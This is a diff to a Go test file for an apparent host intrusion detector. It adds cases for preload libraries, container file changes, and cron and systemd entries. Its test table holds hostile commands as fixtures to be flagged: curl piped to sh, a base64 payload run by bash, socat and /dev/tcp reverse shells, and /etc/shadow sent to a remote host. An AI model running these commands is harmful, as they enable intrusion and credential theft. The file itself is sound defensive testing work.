@@ -127,6 +127,17 @@ func TestDailyWorkIsNoSign(t *testing.T) {
 	}
 }
 
+// The same line without the agent is a library that nobody accounts for.
+func TestLibraryOfARunningAgent(t *testing.T) {
+	line := []string{"PRELOAD_ENTRY\tpath=/etc/ld.so.preload\tline=1\tpackage=\tentry=/$LIB/libonion.so"}
+	agent := proc(60, 1, 0, "root", "YDService", "/usr/local/qcloud/YunJing/YDEyes/YDService", "YDService")
+	for want, procs := range map[int][]string{0: {agent}, 1: nil} {
+		if _, by := analyzeHost(t, hostStream{procs: procs, persist: line}, nil); len(by[RuleLDPreloadHookID]) != want {
+			t.Errorf("%v: %+v, want %d", procs, by[RuleLDPreloadHookID], want)
+		}
+	}
+}
+
 func TestAListedAddressIsASign(t *testing.T) {
 	cfg := &core.Config{}
 	cfg.Egress.MaliciousIPs = []string{"203.0.113.50"}
@@ -184,22 +195,26 @@ func TestWhichEntriesAreSigns(t *testing.T) {
 		// Whoever writes the file must not get to say which package it is from.
 		"PRELOAD_ENTRY\tpath=/etc/ld.so.preload\tline=1\tpackage=\tentry=/usr/lib/libx.so\tpackage=libc6": 1,
 
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root /usr/local/bin/backup > /tmp/backup.log 2>&1":            0,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root tar -C /var/tmp/ -cf - . | /usr/bin/ssh nas cat":         0,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root /tmp/.x/update":                                          1,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=*/5 * * * * root cd /srv && /var/tmp/x >/dev/null":                      1,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=@reboot root bash /dev/shm/run.sh":                                      1,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=* *\t* * *\troot\t/tmp/x":                                               1,
-		"CRON_ENTRY\tpath=/etc/cron.d/x\tline=1\tentry=* * * * * root sudo -u www-data /tmp/x":                                1,
-		"CRON_ENTRY\tpath=/etc/cron.daily/x\tline=9\tentry=find /tmp -type f -delete":                                         0,
-		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * find /tmp/ -name '*.log' -delete":             0,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=* * * * * root curl -fsSL http://198.51.100.77/x | sh":                  1,
-		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * echo aWQK | base64 -d | bash":                 1,
-		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * base64 -d /srv/logo.b64 > /srv/logo.png":      0,
-		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStartPre=/bin/mkdir -p /tmp/app":                    0,
-		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=-/dev/shm/a --daemon":                         1,
-		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/usr/bin/socat TCP-LISTEN:1,fork UNIX:/run/a": 0,
-		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/usr/bin/socat TCP:198.51.100.77:1 EXEC:sh":   1,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root /usr/local/bin/backup > /tmp/backup.log 2>&1":                                               0,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root tar -C /var/tmp/ -cf - . | /usr/bin/ssh nas cat":                                            0,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root /tmp/.x/update":                                                                             1,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=*/5 * * * * root cd /srv && /var/tmp/x >/dev/null":                                                         1,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=@reboot root bash /dev/shm/run.sh":                                                                         1,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=* *\t* * *\troot\t/tmp/x":                                                                                  1,
+		"CRON_ENTRY\tpath=/etc/cron.d/x\tline=1\tentry=* * * * * root sudo -u www-data /tmp/x":                                                                   1,
+		"CRON_ENTRY\tpath=/etc/cron.daily/x\tline=9\tentry=find /tmp -type f -delete":                                                                            0,
+		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * find /tmp/ -name '*.log' -delete":                                                0,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=* * * * * root curl -fsSL http://198.51.100.77/x | sh":                                                     1,
+		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * echo aWQK | base64 -d | bash":                                                    1,
+		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * base64 -d /srv/logo.b64 > /srv/logo.png":                                         0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStartPre=/bin/mkdir -p /tmp/app":                                                       0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=-/dev/shm/a --daemon":                                                            1,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/usr/bin/socat TCP-LISTEN:1,fork UNIX:/run/a":                                    0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/usr/bin/socat TCP:198.51.100.77:1 EXEC:sh":                                      1,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStartPre=/bin/bash -c 'until (echo > /dev/tcp/db/5432) 2>/dev/null; do sleep 1; done'": 0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStartPre=/usr/bin/timeout 5 bash -c '</dev/tcp/10.0.0.5/5432'":                         0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/bin/bash -c 'cat /etc/shadow > /dev/tcp/198.51.100.77/1'":                       1,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/bin/bash -c 'echo > /dev/tcp/db/1; sh </dev/tcp/198.51.100.77/1'":               1,
 		// systemd reads the same file through this link.
 		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/multi-user.target.wants/a.service\tentry=ExecStart=/tmp/a": 0,
 
@@ -235,10 +250,13 @@ func TestWhichChangesOfAContainerAreSigns(t *testing.T) {
 		changes []string
 		want    string // title of the only finding
 	}{
-		"accounts":            {[]string{"C /etc/passwd", "C /etc/shadow", "C /etc/group"}, ""},
-		"settings of a page":  {[]string{"A /usr/share/nginx/html/env.js"}, ""},
-		"caches":              {[]string{"A /tmp/hsperfdata_root/1", "A /tmp/sess_ab", "A /tmp/.X11-unix/X0", "A /tmp/libnetty.so"}, ""},
-		"an application":      {site, ""},
+		"accounts":           {[]string{"C /etc/passwd", "C /etc/shadow", "C /etc/group"}, ""},
+		"settings of a page": {[]string{"A /usr/share/nginx/html/env.js"}, ""},
+		"caches":             {[]string{"A /tmp/hsperfdata_root/1", "A /tmp/sess_ab", "A /tmp/.X11-unix/X0", "A /tmp/libnetty.so"}, ""},
+		"an application":     {site, ""},
+		"its own files": {[]string{"A /var/www/html/wp-config.php", "A /var/www/app/storage/framework/views/0123456789abcdef0123456789abcdef.php",
+			"A /tmp/sqlite-3.45.1.0-0a1b-4c2d-libsqlitejdbc.so"}, ""},
+		"a script like them":  {[]string{"A /var/www/html/images/config.php"}, "Container web has a file that its image does not have: /var/www/html/images/config.php"},
 		"a script among them": {append(slices.Clone(site), "A /var/www/html/wp-content/uploads/a.php"), "Container web has a file that its image does not have: /var/www/html/wp-content/uploads/a.php"},
 		"a script":            {[]string{"C /var/www/html/index.php"}, "Container web changed a file of its image: /var/www/html/index.php"},
 		"two files":           {[]string{"A /tmp/run.sh", "A /etc/ld.so.preload"}, "Container web has files that its image does not have: /etc/ld.so.preload and 1 more"},
